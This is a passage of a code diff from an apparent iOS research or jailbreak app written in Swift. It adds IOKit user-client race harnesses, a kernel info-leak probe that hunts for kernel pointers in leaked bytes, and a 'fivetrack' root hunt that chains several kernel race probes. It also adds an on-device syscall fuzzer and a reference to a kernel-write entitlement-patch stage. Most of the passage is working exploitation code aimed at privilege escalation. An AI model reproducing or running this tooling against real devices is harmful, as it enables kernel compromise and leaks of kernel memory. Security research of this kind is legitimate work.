+            guard let dict = ioMatch(name) else { return nil }
+            let svc = ioGet(0, dict as UnsafeMutableRawPointer?)
+            if svc == 0 { return nil }
+            for t: UInt32 in 0...3 {
+                var c: UInt32 = 0
+                if ioOpen(svc, task, t, &c) == 0 && c != 0 { return c }
+            }
+            return nil
+        }
+
+        func fillSel5V0(token: UInt64, w: UInt32, h: UInt32) -> [UInt8] {
+            var s = [UInt8](repeating: 0, count: 0x6e0)
+            for i in 0..<8 { s[i] = UInt8((token >> (8 * i)) & 0xff) }
+            s[8] = UInt8(w & 0xff); s[9] = UInt8((w >> 8) & 0xff)
+            s[10] = UInt8((w >> 16) & 0xff); s[11] = UInt8((w >> 24) & 0xff)
+            s[12] = UInt8(h & 0xff); s[13] = UInt8((h >> 8) & 0xff)
+            s[14] = UInt8((h >> 16) & 0xff); s[15] = UInt8((h >> 24) & 0xff)
+            let tok32 = UInt32(truncatingIfNeeded: token)
+            s[0x98] = UInt8(tok32 & 0xff); s[0x99] = UInt8((tok32 >> 8) & 0xff)
+            s[0x9a] = UInt8((tok32 >> 16) & 0xff); s[0x9b] = UInt8((tok32 >> 24) & 0xff)
+            s[0x351] = 0
+            return s
+        }
+
+        struct ConnState {
+            let conn: UInt32
+            let token: UInt64
+            let w: UInt32
+            let h: UInt32
+            let sel5kr: Int32
+        }
+
+        func minimal478Sel5(_ conn: UInt32) -> (UInt64, UInt32, UInt32, Int32) {
+            var token: UInt64 = 0
+            var w: UInt32 = 0
+            var h: UInt32 = 0
+            func step(_ sel: UInt32, _ si: UInt32, _ st: Int, _ soc: UInt32, _ sos: Int) -> [UInt64] {
+                var input = [UInt64](repeating: 0, count: max(Int(si), 1))
+                var out = [UInt64](repeating: 0, count: max(Int(soc), 1))
+                var soCnt = soc
+                var stoCnt = sos
+                _ = call(conn, sel, input, si, nil, st, &out, &soCnt, nil, &stoCnt)
+                return out
+            }
+            token = step(4, 0, 0, 1, 0).first ?? 0
+            _ = step(7, 0, 0, 1, 0)
+            let wh = step(8, 0, 0, 2, 0)
+            if wh.count >= 2 {
+                w = UInt32(truncatingIfNeeded: wh[0])
+                h = UInt32(truncatingIfNeeded: wh[1])
+            }
+            let s5 = fillSel5V0(token: token, w: w, h: h)
+            var emptyIn = [UInt64]()
+            var out = [UInt64](repeating: 0, count: 1)
+            var soCnt: UInt32 = 0
+            var stoCnt = 0
+            let kr = s5.withUnsafeBytes { src -> Int32 in
+                call(conn, 5, emptyIn, 0, src.baseAddress!, 0x6e0, &out, &soCnt, nil, &stoCnt)
+            }
+            return (token, w, h, kr)
+        }
+
+        func callScalars(_ conn: UInt32, _ sel: UInt32, _ si: UInt32, _ soc: UInt32,
+                         _ scalars: [UInt64]) -> Int32 {
+            var input = [UInt64](repeating: 0, count: max(Int(si), 1))
+            for (i, v) in scalars.prefix(Int(si)).enumerated() { input[i] = v }
+            var out = [UInt64](repeating: 0, count: max(Int(soc), 1))
+            var soCnt = soc
+            var stoCnt = 0
+            return call(conn, sel, input, si, nil, 0, &out, &soCnt, nil, &stoCnt)
+        }
+
+        func bridgeOrder(round: Int) -> [UInt32] {
+            switch profile {
+            case "20", "tail20": return [20]
+            case "612": return [6, 12]
+            case "12", "tail12": return [12]
+            case "tail1912": return [12, 20]
+            case "rotate":
+                let orders: [[UInt32]] = [
+                    [20, 6, 12], [20, 12, 6], [6, 12, 20], [12, 20, 6],
+                ]
+                return orders[round % orders.count]
+            default: return [20, 6, 12]
+            }
+        }
+
+        func usesLightTail(_ p: String) -> Bool {
+            p == "tail12" || p == "tail20" || p == "tail1912" || p == "tailall"
+        }
+
+        func imfStep(_ conn: UInt32, sel: UInt32, si: UInt32, soc: UInt32) -> Int32 {
+            var input = [UInt64](repeating: 0, count: max(Int(si), 1))
+            var out = [UInt64](repeating: 0, count: max(Int(soc), 1))
+            var soCnt = soc
+            var stoCnt = 0
+            return call(conn, sel, input, si, nil, 0, &out, &soCnt, nil, &stoCnt)
+        }
+
+        func runLightTail(_ conn: UInt32, tailOk: inout [UInt32: Int],
+                          tailHist: inout [UInt32: [UInt32: Int]]) {
+            for sel: UInt32 in [18, 25] {
+                let kr = imfStep(conn, sel: sel, si: 0, soc: 1)
+                let u = UInt32(bitPattern: kr)
+                tailHist[sel, default: [:]][u, default: 0] += 1
+                if kr == 0 { tailOk[sel, default: 0] += 1 }
+            }
+            if profile == "tail1912" {
+                let kr = callScalars(conn, 19, 1, 0, [1])
+                let u = UInt32(bitPattern: kr)
+                tailHist[19, default: [:]][u, default: 0] += 1
+                if kr == 0 { tailOk[19, default: 0] += 1 }
+            }
+        }
+
+        func runBridges(_ st: ConnState, round: Int, bridgeOk: inout [UInt32: Int],
+                        bridgeHist: inout [UInt32: [UInt32: Int]]) {
+            let tok = st.token
+            for sel in bridgeOrder(round: round) {
+                let kr: Int32
+                switch sel {
+                case 20:
+                    kr = callScalars(st.conn, 20, 2, 0, [tok, 0])
+                case 6:
+                    // Table pin uses si=3, zeros; token/w,h path never returned [O clcdfuzz].
+                    kr = callScalars(st.conn, 6, 3, 0, [0, 0, 0])
+                case 12:
+                    kr = callScalars(st.conn, 12, 1, 0, [0])
+                default:
+                    continue
+                }
+                let u = UInt32(bitPattern: kr)
+                bridgeHist[sel, default: [:]][u, default: 0] += 1
+                if kr == 0 { bridgeOk[sel, default: 0] += 1 }
+            }
+        }
+
+        func sel15(_ conn: UInt32, _ token: UInt64, w1: UInt64) -> Int32 {
+            var input: [UInt64] = [token, w1]
+            var out = [UInt64](repeating: 0, count: 1)
+            var soCnt: UInt32 = 1
+            var stoCnt = 0
+            return call(conn, 15, input, 2, nil, 0, &out, &soCnt, nil, &stoCnt)
+        }
+
+        var rounds = 0
+        var sel5ok = 0, sel5fail = 0
+        var sel15ok = 0
+        var krHist: [UInt32: Int] = [:]
+        var bridgeOk: [UInt32: Int] = [:]
+        var bridgeHist: [UInt32: [UInt32: Int]] = [:]
+        var tailOk: [UInt32: Int] = [:]
+        var tailHist: [UInt32: [UInt32: Int]] = [:]
+        var firstSel15OkRound: Int?
+        var sel15BurstIdx = 0
+
+        while rounds < iters && Date() < deadline {
+            guard let c1 = openConn(), let c2 = openConn() else {
+                return "imfrace5b: cannot open two \(name) connections (round \(rounds))\n"
+            }
+            let (tok1, w1, h1, k5a) = minimal478Sel5(c1)
+            let (tok2, w2, h2, k5b) = minimal478Sel5(c2)
+            if k5a == 0 { sel5ok += 1 } else { sel5fail += 1 }
+            if k5b == 0 { sel5ok += 1 } else { sel5fail += 1 }
+
+            let states = [
+                ConnState(conn: c1, token: tok1, w: w1, h: h1, sel5kr: k5a),
+                ConnState(conn: c2, token: tok2, w: w2, h: h2, sel5kr: k5b),
+            ]
+
+            for _ in 0..<bursts {
+                for st in states where st.sel5kr == 0 {
+                    if usesLightTail(profile) {
+                        runLightTail(st.conn, tailOk: &tailOk, tailHist: &tailHist)
+                    }
+                    runBridges(st, round: rounds, bridgeOk: &bridgeOk, bridgeHist: &bridgeHist)
+                    let w1: UInt64 = (sel15BurstIdx & 1) == 0 ? 0 : 1
+                    let kr = sel15(st.conn, st.token, w1: w1)
+                    sel15BurstIdx += 1
+                    let u = UInt32(bitPattern: kr)
+                    krHist[u, default: 0] += 1
+                    if kr == 0 {
+                        sel15ok += 1
+                        if firstSel15OkRound == nil { firstSel15OkRound = rounds }
+                    }
+                }
+            }
+            _ = ioClose(c1)
+            _ = ioClose(c2)
+            rounds += 1
+        }
+
+        let hist = krHist.sorted { $0.key < $1.key }
+            .map { String(format: "0x%08x=%d", $0.key, $0.value) }
+            .joined(separator: " ")
+        func bridgeSummary(_ sel: UInt32) -> String {
+            let ok = bridgeOk[sel] ?? 0
+            let h = bridgeHist[sel]?.sorted { $0.key < $1.key }
+                .map { String(format: "0x%08x=%d", $0.key, $0.value) }
+                .joined(separator: " ") ?? "(none)"
+            return "  bridge sel\(sel) ok=\(ok) kr: \(h)"
+        }
+        func tailSummary(_ sel: UInt32) -> String {
+            let ok = tailOk[sel] ?? 0
+            let h = tailHist[sel]?.sorted { $0.key < $1.key }
+                .map { String(format: "0x%08x=%d", $0.key, $0.value) }
+                .joined(separator: " ") ?? "(none)"
+            return "  tail sel\(sel) ok=\(ok) kr: \(h)"
+        }
+        var lines = [
+            "imfrace5b: \(rounds) round(s), \(name), bursts/round=\(bursts), profile=\(profile)",
+            "  sel5 ok/fail: \(sel5ok)/\(sel5fail)",
+        ]
+        if usesLightTail(profile) {
+            lines.append(tailSummary(18))
+            lines.append(tailSummary(25))
+            if profile == "tail1912" { lines.append(tailSummary(19)) }
+        }
+        lines += [
+            bridgeSummary(20),
+            bridgeSummary(6),
+            bridgeSummary(12),
+            "  sel15 ok: \(sel15ok)",
+            "  sel15 kr histogram: \(hist.isEmpty ? "(none)" : hist)",
+        ]
+        if let r = firstSel15OkRound {
+            lines.append("  first sel15 success at round \(r)")
+        }
+        if getuid() == 0 { lines.insert("*** uid 0 ***", at: 1) }
+        lines.append("  uid=\(getuid()) — survived (no panic this window)")
+        return lines.joined(separator: "\n") + "\n"
+    }
+
+    private func ioExactMethodProbe(service: String, label: String,
+                                    probes: [(Int, Int, Int, Int, Int)]) -> String {
+        guard let kit = dlopen("/System/Library/Frameworks/IOKit.framework/IOKit", RTLD_LAZY) else {
+            return "\(label): dlopen IOKit failed\n"
+        }
+        defer { dlclose(kit) }
+        guard let fMatch = dlsym(kit, "IOServiceMatching"),
+              let fGet = dlsym(kit, "IOServiceGetMatchingService"),
+              let fOpen = dlsym(kit, "IOServiceOpen"),
+              let fClose = dlsym(kit, "IOServiceClose"),
+              let fTask = dlsym(kit, "mach_task_self_"),
+              let fCM = dlsym(kit, "IOConnectCallMethod") else {
+            return "\(label): dlsym missing\n"
+        }
+        let ioMatch = unsafeBitCast(fMatch, to:
+            (@convention(c) (UnsafePointer<CChar>) -> UnsafeMutableRawPointer?).self)
+        let ioGet = unsafeBitCast(fGet, to:
+            (@convention(c) (UInt32, UnsafeMutableRawPointer?) -> UInt32).self)
+        let ioOpen = unsafeBitCast(fOpen, to:
+            (@convention(c) (UInt32, UInt32, UInt32, UnsafeMutablePointer<UInt32>?) -> Int32).self)
+        let ioClose = unsafeBitCast(fClose, to: (@convention(c) (UInt32) -> Int32).self)
+        let task = fTask.assumingMemoryBound(to: UInt32.self).pointee
+        typealias CMFn = @convention(c) (UInt32, UInt32, UnsafePointer<UInt64>?, UInt32,
+                                         UnsafeRawPointer?, Int, UnsafeMutablePointer<UInt64>?,
+                                         UnsafeMutablePointer<UInt32>?, UnsafeMutableRawPointer?,
+                                         UnsafeMutablePointer<Int>?) -> Int32
+        let call = unsafeBitCast(fCM, to: CMFn.self)
+
+        guard let dict = ioMatch(service) else {
+            return "\(label): IOServiceMatching(\(service)) failed\n"
+        }
+        let svc = ioGet(0, dict as UnsafeMutableRawPointer?)
+        if svc == 0 { return "\(label): service not present\n" }
+        var conn: UInt32 = 0
+        var usedType: UInt32 = 0
+        var opened = false
+        for t: UInt32 in 0...3 {
+            conn = 0
+            if ioOpen(svc, task, t, &conn) == 0 && conn != 0 {
+                usedType = t; opened = true; break
+            }
+        }
+        if !opened { return "\(label): cannot open \(service) (t0..t3)\n" }
+
+        var lines = ["\(label): \(service) type \(usedType) — \(probes.count) exact-size selectors"]
+        for (sel, si, st, soc, sos) in probes {
+            var input = [UInt64](repeating: 0, count: max(si, 1))
+            var sIn = [UInt8](repeating: 0, count: max(st, 1))
+            var sOut = [UInt8](repeating: 0, count: max(sos, 1))
+            var out = [UInt64](repeating: 0, count: max(soc, 1))
+            var soCnt: UInt32 = UInt32(soc)
+            var stoCnt = sos
+            let kr = sIn.withUnsafeBytes { src -> Int32 in
+                sOut.withUnsafeMutableBytes { dst -> Int32 in
+                    call(conn, UInt32(sel), input, UInt32(si),
+                         st > 0 ? src.baseAddress! : nil, st, &out, &soCnt,
+                         sos > 0 ? dst.baseAddress! : nil, &stoCnt)
+                }
+            }
+            lines.append(String(format: "  sel %-2d st_in=%#x st_out=%#x -> 0x%08x",
+                                sel, st, sos, UInt32(bitPattern: kr)))
+        }
+        _ = ioClose(conn)
         return lines.joined(separator: "\n") + "\n"
     }
 
@@ -3850,6 +6620,150 @@ final class BuiltinShell: ShellLike {
     // structured PTE readback, which this client cannot produce. The §4B signal
     // on this route is the destination content-class comparison (staleRead vs
     // re-prepared), printed below.
+    // MARK: - DIDeviceIOUserClient F1 info-leak probe
+    //
+    // Calls AppleDiskImageDevice / DIDeviceIOUserClient sel[6]:
+    //   inScalar=[counter], outStruct=0xc58 (3160 bytes)
+    // On the COPY path (device_count > counter) the kernel copies 3160 bytes
+    // from device_obj+0x9c+counter*0xc58 to userspace with no dst-zeroing [O].
+    // The output is scanned for non-zero bytes; structured (non-zero, non-pad)
+    // content in expected-padding regions would confirm the info-leak [I].
+    //
+    // Service may be absent without a mounted disk image. `dirace` without a
+    // prior `probe -didevice` will report the absent-service case cleanly.
+    private func cmdDIRace(args: [String]) -> String {
+        let iters   = args.first.flatMap            { Int($0) } ?? 8
+        let rounds  = args.dropFirst().first.flatMap { Int($0) } ?? 2
+        let maxCtr  = args.dropFirst(2).first.flatMap { UInt64($0) } ?? 32
+
+        guard let kit = dlopen("/System/Library/Frameworks/IOKit.framework/IOKit", RTLD_LAZY) else {
+            return "dirace: dlopen IOKit failed\n"
+        }
+        defer { dlclose(kit) }
+        guard let fMatch = dlsym(kit, "IOServiceMatching"),
+              let fGet   = dlsym(kit, "IOServiceGetMatchingService"),
+              let fOpen  = dlsym(kit, "IOServiceOpen"),
+              let fClose = dlsym(kit, "IOServiceClose"),
+              let fTask  = dlsym(kit, "mach_task_self_"),
+              let fCM    = dlsym(kit, "IOConnectCallMethod") else {
+            return "dirace: IOKit symbols missing\n"
+        }
+        let ioMatch = unsafeBitCast(fMatch, to: (@convention(c) (UnsafePointer<CChar>) -> UnsafeMutableRawPointer?).self)
+        let ioGet   = unsafeBitCast(fGet,   to: (@convention(c) (UInt32, UnsafeMutableRawPointer?) -> UInt32).self)
+        let ioOpen  = unsafeBitCast(fOpen,  to: (@convention(c) (UInt32, UInt32, UInt32, UnsafeMutablePointer<UInt32>?) -> Int32).self)
+        let ioClose = unsafeBitCast(fClose, to: (@convention(c) (UInt32) -> Int32).self)
+        let callM   = unsafeBitCast(fCM, to: (@convention(c)
+            (UInt32, UInt32,
+             UnsafePointer<UInt64>?, UInt32, UnsafeMutablePointer<UInt64>?, UnsafeMutablePointer<UInt32>?,
+             UnsafeRawPointer?, Int, UnsafeMutableRawPointer?, UnsafeMutablePointer<Int>?) -> Int32).self)
+        let task = fTask.assumingMemoryBound(to: UInt32.self).pointee
+
+        guard let dict = ioMatch("AppleDiskImageDevice") else {
+            return "dirace: IOServiceMatching failed\n"
+        }
+        let svc = ioGet(0, dict)
+        guard svc != 0 else {
+            return "dirace: no AppleDiskImageDevice instance (no disk image mounted)\n" +
+                   "  → mount a disk image first, then re-run\n"
+        }
+
+        // Try types 0-7 to find a working connection
+        var conn: UInt32 = 0
+        var openType: UInt32 = 0xFF
+        for t: UInt32 in 0..<8 {
+            var c: UInt32 = 0
+            if ioOpen(svc, task, t, &c) == 0 && c != 0 {
+                conn = c; openType = t; break
+            }
+        }
+        guard conn != 0 else {
+            return "dirace: IOServiceOpen types 0-7 all failed (entitlement gated?)\n"
+        }
+        defer { _ = ioClose(conn) }
+
+        var lines = [String]()
+        lines.append(String(format: "dirace: svc=0x%x type=%u conn=0x%x iters=%d rounds=%d maxCtr=%llu",
+                            svc, openType, conn, iters, rounds, maxCtr))
+        lines.append("  sel[6] dispatch table [O] 0xfffffff007d685a8 — inSc=1 outSt=0xc58 (3160 B)")
+        lines.append("  copy path fires when device_count > counter_arg [O]")
+
+        var totalCopyHits = 0
+        var totalLeakBytes = 0
+
+        for round in 1...rounds {
+            for iter in 1...iters {
+                for counter in 0..<maxCtr {
+                    var inSc = counter
+                    // 0xCC fill: distinguishes unwritten bytes from zero-initialized
+                    var outBuf = [UInt8](repeating: 0xCC, count: 0xc58)
+                    var outSize = 0xc58
+                    var outScCnt: UInt32 = 0
+                    var outSc = UInt64(0)
+                    let kr = callM(conn, 6,
+                                   &inSc, 1, &outSc, &outScCnt,
+                                   nil, 0, &outBuf, &outSize)
+                    guard kr == 0 else {
+                        lines.append(String(format: "  r%d i%d ctr%llu: kr=0x%08x (not success)",
+                                            round, iter, counter, UInt32(bitPattern: kr)))
+                        break  // stop counter scan for this iter on error
+                    }
+                    // Count bytes that differ from our 0xCC fill (kernel wrote them)
+                    let writtenBytes = outBuf.prefix(outSize).filter { $0 != 0xCC }.count
+                    // Count non-zero written bytes (actual data vs kernel-zeroed)
+                    let nonZeroBytes = outBuf.prefix(outSize).filter { $0 != 0xCC && $0 != 0x00 }.count
+                    // First non-zero written offset
+                    let firstNZ = outBuf.prefix(outSize).firstIndex(where: { $0 != 0xCC && $0 != 0x00 }) ?? -1
+                    // Count 0xCC bytes remaining (unwritten regions = kernel didn't touch them)
+                    let unwrittenBytes = outBuf.prefix(outSize).filter { $0 == 0xCC }.count
+
+                    if writtenBytes > 0 {
+                        totalCopyHits += 1
+                        totalLeakBytes += nonZeroBytes
+                        lines.append(String(format:
+                            "  r%d i%d ctr%llu: COPY written=%d nonZero=%d unwritten=%d firstNZ=0x%03x",
+                            round, iter, counter, writtenBytes, nonZeroBytes, unwrittenBytes, firstNZ))
+                        if nonZeroBytes > 0 && firstNZ >= 0 {
+                            // Show 32 bytes around the first non-zero field
+                            let start = max(0, firstNZ & ~7)
+                            let end   = min(outSize, start + 64)
+                            let slice = outBuf[start..<end].map { String(format: "%02x", $0) }.joined(separator: " ")
+                            lines.append("    leak preview [+0x\(String(format: "%03x", start))]: \(slice)")
+                            // Heuristic: check if any 8-byte aligned value looks like a kernel pointer
+                            for off in stride(from: start, to: end - 7, by: 8) {
+                                let v = outBuf.withUnsafeBytes { $0.load(fromByteOffset: off, as: UInt64.self) }
+                                if v & 0xFFFFFF0000000000 == 0xFFFFFF0000000000 {
+                                    lines.append(String(format: "    [+0x%03x] KERNEL-PTR-SHAPE 0x%016llx", off, v))
+                                }
+                            }
+                        }
+                        break  // found live data, don't scan higher counters this iter
+                    } else {
+                        // All 0xCC or all zero — either bzero path or no data yet
+                        lines.append(String(format:
+                            "  r%d i%d ctr%llu: ZERO/EMPTY written=%d unwritten=%d",
+                            round, iter, counter, writtenBytes, unwrittenBytes))
+                        if counter == maxCtr - 1 {
+                            lines.append("    → all counters returned empty (device_count may be 0)")
+                        }
+                    }
+                }
+            }
+        }
+
+        lines.append(String(format: "dirace summary: copyHits=%d totalNonZeroBytes=%d",
+                            totalCopyHits, totalLeakBytes))
+        if totalCopyHits == 0 {
+            lines.append("  no copy-path trigger observed — device may be idle (no I/O in flight)")
+            lines.append("  try: initiate disk image I/O then re-run dirace")
+        } else if totalLeakBytes == 0 {
+            lines.append("  copy path triggered but output fully zeroed — struct may be zero-initialized")
+        } else {
+            lines.append("  NON-ZERO bytes in copy-path output — info-leak candidate CONFIRMED [O]")
+            lines.append("  compare non-zero offsets against expected struct layout to assess severity")
+        }
+        return lines.joined(separator: "\n") + "\n"
+    }
+
     private func cmdJRace(args: [String]) -> String {
         let iterations = args.first.flatMap { Int($0) } ?? 6
         let rounds = args.dropFirst().first.flatMap { Int($0) } ?? 2
@@ -3864,9 +6778,8 @@ final class BuiltinShell: ShellLike {
             try client.preflight()
         } catch {
             lines.append("  preflight failed: \(error)")
-            lines.append("  → the JPEG encoder session never came up. Run stage C " +
-                         "(`python3 sptm_jb.py --stage C`) to apply the 4-kwrite32")
-            lines.append("    entitlement patch, then re-run. No campaign was attempted.")
+            lines.append("  → JPEG session blocked (ent gate). Needs kernel write + stage C patch")
+            lines.append("    (not available from app alone — docs/OPERATIONAL_TRUTH.md). No campaign run.")
             return lines.joined(separator: "\n") + "\n"
         }
         lines.append("  §4A: IOServiceOpen + s8 session start OK — real JPEG DMA submission path")
@@ -4291,6 +7204,32 @@ final class BuiltinShell: ShellLike {
         RaceTrace.trace("gcprobe[\(mode)]: bind=\(bindMode) verdict=\(verdict) " +
                         "drop=\(drop)KB held=\(heldMB)MB spray=\(sprayed)")
         return lines.joined(separator: "\n") + "\n"
+    }
+
+    /// Five-track root hunt: SPTM race, NECP, IOSurface, IMF race, ImageIO ASTC.
+    private func cmdFiveTrack(args: [String]) -> String {
+        let quick = args.contains("quick")
+        var out: [String] = ["fivetrack — five parallel root-track probes (bounded)"]
+        out.append("=== [1/5] SPTM §4C race (classic VT, small) ===")
+        out.append(cmdRace(args: quick ? ["2", "1", "classic", "2", "32"] : ["4", "2", "classic", "4", "64"]))
+        out.append("=== [2/5] NECP setsockopt reach (112507) ===")
+        out.append(NECPProbe.run().joined(separator: "\n"))
+        out.append("=== [3/5] IOSurface 112477 (sel 17 async + sel 5/19 pin) ===")
+        for pin in ["17 async pin", "5 pin sync", "19 pin st=8 sto=256"] {
+            out.append(cmdIOSCall(args: pin.split(separator: " ").map(String.init)))
+        }
+        if !quick {
+            out.append(cmdIOSCliRace(args: ["secs=12", "churn=2", "storm=2", "sel17=24"]))
+        } else {
+            out.append("  (skipped iosclirace — quick mode)")
+        }
+        out.append("=== [4/5] IMF 112459 bring-up + race ===")
+        out.append(cmdIMFBringup(args: []))
+        out.append(cmdIMFRace(args: [quick ? "150" : "300"]))
+        out.append("=== [5/5] ImageIO ASTC corpus ===")
+        out.append(AstcProbe.run(subdir: "astc_vectors", limit: quick ? 20 : 40).joined(separator: "\n"))
+        out.append("fivetrack: done (no kernel write claimed)")
+        return out.joined(separator: "\n") + "\n"
     }
 
     // MARK: - avcfuzz (out-of-process AVC decode campaign)
@@ -4887,6 +7826,138 @@ final class BuiltinShell: ShellLike {
                      (passed == cases.count ? "OK" : "DEGRADED"))
         for f in failures { lines.append("    ↳ \(f)") }
         return lines.joined(separator: "\n") + "\n"
+    }
+
+    // MARK: - ksysfuzz (§ new: on-device BSD syscall surface campaign)
+    //
+    // Drives the 558-entry bsd_syscall_table plus a sysctl/attrlist/proc_info
+    // corpus with structured, canary-guarded arguments.  Every call is written
+    // to a crash-surviving journal *before* it runs, so a kernel panic that
+    // reboots the phone still identifies the culprit batch (the journal is
+    // rolled to <name>.prev when the next campaign starts).  Oracles: a canary
+    // byte outside the buffer the kernel was told about changed, or a guard
+    // changed, or the panic itself.
+    private static let ksysfuzzHelp = """
+        ksysfuzz start [MODE] [MAXN] [ITERS] [SEEDHEX]
+                          on-device BSD syscall / mach-trap fuzz campaign
+                          (detached thread).
+                          MODE: sweep | rand | all | sysctl | attr | proc | mach
+                          MAXN: highest syscall number (default 557)
+                          ITERS: call budget (0 = whole mode); SEEDHEX: rng seed
+        ksysfuzz sweep|all|rand|sysctl|attr|proc|mach [MAXN] [ITERS] [SEEDHEX]
+                          shorthand for the same (mach = the 30 non-destructive
+                          mach traps, invoked as syscall(-trap, ...))
+        ksysfuzz one N [ITERS] [SEEDHEX]
+                          deep random fuzz of syscall N only
+        ksysfuzz tone N [ITERS] [SEEDHEX]
+                          deep random fuzz of mach trap N only
+        ksysfuzz status   running=, cursor, errno histogram, oob/weak counts
+        ksysfuzz stop     stop the running campaign
+        ksysfuzz journal [N]
+                          decode the N newest committed journal records
+        ksysfuzz jbisect [N]
+                          decode the N newest records of the bisect-replay
+                          journal (<journal>.bisect) — after a replay that killed
+                          the process, the last record names the exact culprit
+        ksysfuzz bisect LO HI
+                          replay journal records seq LO..HI one call at a time
+        ksysfuzz hits [N] tail the OOB/overrun hit log
+        """
+
+    private var ksysfuzzJournal: String { docDir + "/ksysfuzz_journal.bin" }
+
+    private func cmdKSysFuzz(args: [String]) -> String {
+        let sub = args.first ?? "help"
+        let jpath = ksysfuzzJournal
+        switch sub {
+        case "status":
+            var buf = [CChar](repeating: 0, count: 2048)
+            _ = spby_ksysfuzz_status(&buf, buf.count)
+            return String(cString: buf)
+        case "stop":
+            let was = spby_ksysfuzz_running()
+            _ = spby_ksysfuzz_stop()
+            return "ksysfuzz stop requested (was_running=\(was))\n"
+        case "poke":
+            spby_kfuzz_poke()
+            return "ksysfuzz poke: SIGALRM sent to fuzzing thread\n"
+        case "journal", "tail":
+            let n = args.count > 1 ? (Int(args[1]) ?? 40) : 40
+            let cap = 1 << 20
+            var buf = [CChar](repeating: 0, count: cap)
+            _ = spby_kfuzz_journal_dump(jpath, Int32(n), &buf, cap)
+            return String(cString: buf)
+        case "jbisect":
+            let n = args.count > 1 ? (Int(args[1]) ?? 40) : 40
+            let cap = 1 << 20
+            var buf = [CChar](repeating: 0, count: cap)
+            _ = spby_kfuzz_journal_dump(jpath + ".bisect", Int32(n), &buf, cap)
+            return String(cString: buf)
+        case "bisect":
+            guard args.count >= 3, let lo = UInt64(args[1]), let hi = UInt64(args[2]) else {
+                return "usage: ksysfuzz bisect <seq_lo> <seq_hi>\n"
+            }
+            if spby_kfuzz_bisect(jpath, lo, hi) != 0 {
+                return "ksysfuzz bisect: could not start (already running?)\n"
+            }
+            return "ksysfuzz bisect started seq \(lo)...\(hi) — poll 'ksysfuzz status'\n"
+        case "hits":
+            let n = args.count > 1 ? (Int(args[1]) ?? 30) : 30
+            let path = jpath + ".hits"
+            guard let text = try? String(contentsOfFile: path, encoding: .utf8) else {
+                return "ksysfuzz hits: none at \(path)\n"
+            }
+            let rows = text.split(separator: "\n", omittingEmptySubsequences: false)
+            return "--- ksysfuzz hits (\(rows.count) records) ---\n"
+                + rows.suffix(max(1, n)).joined(separator: "\n") + "\n"
+        case "one":
+            guard args.count >= 2, let num = Int(args[1]) else {
+                return "usage: ksysfuzz one <sysno> [iters] [seedhex]\n"
+            }
+            let iters = args.count > 2 ? (Int(args[2]) ?? 0) : 0
+            let seed = args.count > 3 ? (UInt64(args[3], radix: 16) ?? 0) : 0
+            if spby_ksysfuzz_start(jpath, "one:\(num)", 557, iters, seed) != 0 {
+                return "ksysfuzz: could not start (already running?)\n"
+            }
+            return "ksysfuzz one:\(num) started iters=\(iters == 0 ? "all" : String(iters)) "
+                + "seed=\(String(seed, radix: 16))\n  journal=\(jpath)\n"
+        case "tone":
+            guard args.count >= 2, let num = Int(args[1]) else {
+                return "usage: ksysfuzz tone <trapno> [iters] [seedhex]\n"
+            }
+            let iters = args.count > 2 ? (Int(args[2]) ?? 0) : 0
+            let seed = args.count > 3 ? (UInt64(args[3], radix: 16) ?? 0) : 0
+            if spby_ksysfuzz_start(jpath, "tone:\(num)", 557, iters, seed) != 0 {
+                return "ksysfuzz: could not start (already running?)\n"
+            }
+            return "ksysfuzz tone:\(num) (mach trap) started iters=\(iters == 0 ? "all" : String(iters)) "
+                + "seed=\(String(seed, radix: 16))\n  journal=\(jpath)\n"
+        case "start", "sweep", "all", "rand", "sysctl", "attr", "proc", "mach":
+            var mode = "sweep"
+            var rest: [String]
+            if ["sweep", "all", "rand", "sysctl", "attr", "proc", "mach"].contains(sub) {
+                mode = sub
+                rest = Array(args.dropFirst())
+            } else {
+                rest = Array(args.dropFirst())
+                mode = rest.count > 0 ? rest[0] : "sweep"
+                rest = rest.count > 0 ? Array(rest.dropFirst()) : []
+            }
+            let maxn = rest.count > 0 ? (Int(rest[0]) ?? 557) : 557
+            let iters = rest.count > 1 ? (Int(rest[1]) ?? 0) : 0
+            let seed = rest.count > 2 ? (UInt64(rest[2], radix: 16) ?? 0) : 0
+            if spby_ksysfuzz_start(jpath, mode, Int32(maxn), iters, seed) != 0 {
+                return "ksysfuzz: could not start (already running?) — try 'ksysfuzz status'\n"
+            }
+            return """
+                ksysfuzz started mode=\(mode) maxn=\(maxn) iters=\(iters == 0 ? "whole-mode" : String(iters)) seed=\(String(seed, radix: 16))
+                  journal=\(jpath)
+                  poll: ksysfuzz status    read-back: ksysfuzz journal
+                  after a panic reboot the culprit batch is in \(jpath).prev
+                """
+        default:
+            return Self.ksysfuzzHelp + "\n"
+        }
     }
 
     private func cmdSysctl(args: [String]) -> String {
@@ -5904,6 +8975,8 @@ public final class SSHServer: ObservableObject {
     private var listener: NWListener?
     private let queue = DispatchQueue(label: "spby.ssh")
     private var sessions: [UUID: SSHSession] = [:]
+    private var startCompletion: ((Bool) -> Void)?
+    private var keepAliveActive = false
 
     public init(port: UInt16 = 2222) {
         self.port = port
@@ -5916,6 +8989,7 @@ public final class SSHServer: ObservableObject {
                 DispatchQueue.main.async { completion(self.isRunning) }
                 return
             }
+            self.startCompletion = completion
             do {
                 let listener = try NWListener(
                     using: .tcp, on: NWEndpoint.Port(rawValue: self.port)!)
@@ -5937,11 +9011,27 @@ public final class SSHServer: ObservableObject {
                     guard let self = self else { return }
                     switch state {
                     case .ready:
-                        DispatchQueue.main.async { self.isRunning = true }
+                        if !self.keepAliveActive {
+                            self.keepAliveActive = true
+                            BackgroundKeepAlive.start(reason: "ssh-server")
+                        }
+                        DispatchQueue.main.async {
+                            self.isRunning = true
+                            self.startCompletion?(true)
+                            self.startCompletion = nil
+                        }
                         self.log?("ssh: listening on port \(self.port)")
-                    case .failed:
-                        DispatchQueue.main.async { self.isRunning = false }
-                        self.log?("ssh: listener failed")
+                    case .failed(let err):
+                        if self.keepAliveActive {
+                            self.keepAliveActive = false
+                            BackgroundKeepAlive.stop()
+                        }
+                        DispatchQueue.main.async {
+                            self.isRunning = false
+                            self.startCompletion?(false)
+                            self.startCompletion = nil
+                        }
+                        self.log?("ssh: listener failed: \(err)")
                     default:
                         break
                     }
@@ -5951,7 +9041,8 @@ public final class SSHServer: ObservableObject {
             } catch {
                 self.log?("ssh: could not open port \(self.port): \(error)")
                 DispatchQueue.main.async {
-                    completion(false)
+                    self.startCompletion?(false)
+                    self.startCompletion = nil
                     self.isRunning = false
                 }
                 return
@@ -5966,6 +9057,10 @@ public final class SSHServer: ObservableObject {
